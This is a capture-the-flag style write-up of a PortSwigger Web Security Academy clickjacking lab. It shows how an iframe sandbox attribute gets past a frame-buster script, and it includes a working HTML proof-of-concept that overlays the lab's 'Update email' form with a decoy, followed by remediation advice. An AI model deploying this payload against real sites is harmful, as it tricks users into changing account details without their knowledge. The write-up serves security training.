@@ -1,0 +1,95 @@
+# Lab: Clickjacking with a Frame Buster Script
+
+**Platform:** PortSwigger Web Security Academy
+**Category:** Clickjacking (UI Redressing)
+**Level:** Apprentice
+**Status:** Solved
+
+## Problem
+
+This lab is protected by a **frame buster** — client-side JavaScript on the target page that detects when it is loaded inside a frame and breaks out of it (typically by checking `if (top != self) { top.location = self.location; }` or similar), preventing normal clickjacking.
+
+The goal is to defeat the frame buster and change the victim's email address via a "Click me" decoy, the same way as the previous lab, but now with the script actively trying to stop the page from being framed at all.
+
+Test credentials: `wiener:peter`
+
+**Constraint:** The final email used cannot be one already registered to another account.
+
+## Discovery / Exploitation
+
+### Why a normal iframe fails here
+
+A standard frame buster script runs as soon as the framed page loads, detects `window.top !== window.self`, and forces the top-level page to navigate away or forces itself out of the iframe — breaking the clickjacking layout before the victim can click anything.
+
+### The bypass: `sandbox="allow-forms"`
+
+The HTML5 `iframe` `sandbox` attribute, when applied with no value, disables scripts, forms, popups, and other capabilities inside the framed page. Critically, **sandboxing disables JavaScript execution by default** — including the frame buster script itself.
+
+By setting:
+```html
+<iframe sandbox="allow-forms" src="...">
+```
+
+- The `sandbox` attribute **blocks all script execution** inside the iframe by default, so the frame buster never runs.
+- `allow-forms` is added back selectively, re-enabling **form submission** — which is exactly the capability needed for the victim to still submit the "Update email" form.
+
+This is the key insight: the sandbox removes JavaScript wholesale (killing the defense), while re-granting only the one permission (form submission) the attack actually needs.
+
+### Building the attack
+
+1. Log in as `wiener` and confirm the "Update email" form/button location on `/my-account`.
+2. On the exploit server, build the usual two-layer page (invisible iframe over visible decoy), but add `sandbox="allow-forms"` to the iframe.
+3. Use the `email` URL parameter to prepopulate the new email address, as in the previous lab.
+4. Calibrate position at a visible opacity, then make the iframe invisible and deliver.
+
+## Proof of Concept
+
+```html
+<style>
+    iframe {
+        position: relative;
+        width: 500px;
+        height: 600px;
+        opacity: 0.1;
+        z-index: 2;
+    }
+
+    div {
+        position: absolute;
+        top: 480px;
+        left: 80px;
+        z-index: 1;
+    }
+</style>
+
+<div>Click me</div>
+
+<iframe
+    sandbox="allow-forms"
+    src="https://YOUR-LAB-ID.web-security-academy.net/my-account?email=test1233@test.com">
+</iframe>
+```
+
+| Property | Purpose |
+|---|---|
+| `sandbox="allow-forms"` | Disables all scripts in the framed page (killing the frame buster) while still permitting form submission, which the attack depends on |
+| `email=...` (URL parameter) | Prepopulates the "Update email" field with the attacker's address, same technique as the previous lab |
+| `opacity: 0.1` → low final value | Used to calibrate alignment visually, then lowered to make the real page invisible |
+| `z-index` layering | Keeps the real (sandboxed) iframe on top so the click lands on the real button, decoy visible underneath |
+| `top` / `left` | Positions "Click me" exactly over the "Update email" button, found by visual calibration rather than guessing |
+
+**Result:** The frame buster script never executed because of the sandbox restriction, so the page stayed framed. The victim clicked "Click me," which submitted the real form with the attacker's email, and the account email was changed. The lab was solved.
+
+## Remediation
+
+1. **Do not rely on JavaScript frame busting as a defense.** It runs client-side and can be neutralized in multiple ways — not just `sandbox`, but also disabling JavaScript, intercepting `window.top` assignments, or using `X-Frame-Options`-unaware older browsers. Frame busters are a weak, bypassable control.
+
+2. **Use HTTP response headers instead**, which browsers enforce before the page (and its scripts) ever execute, so there is nothing for an attacker to neutralize:
+   ```
+   Content-Security-Policy: frame-ancestors 'none';
+   X-Frame-Options: DENY
+   ```
+
+3. **`SameSite=Lax` or `Strict` cookies** as defense in depth, independent of framing defenses.
+
+4. **Sensitive state-changing actions (like changing account email) should require re-confirmation** — e.g. a confirmation email sent to the new address — so that even a successful clickjacking attack cannot complete an account takeover without further victim action or access to the new inbox.
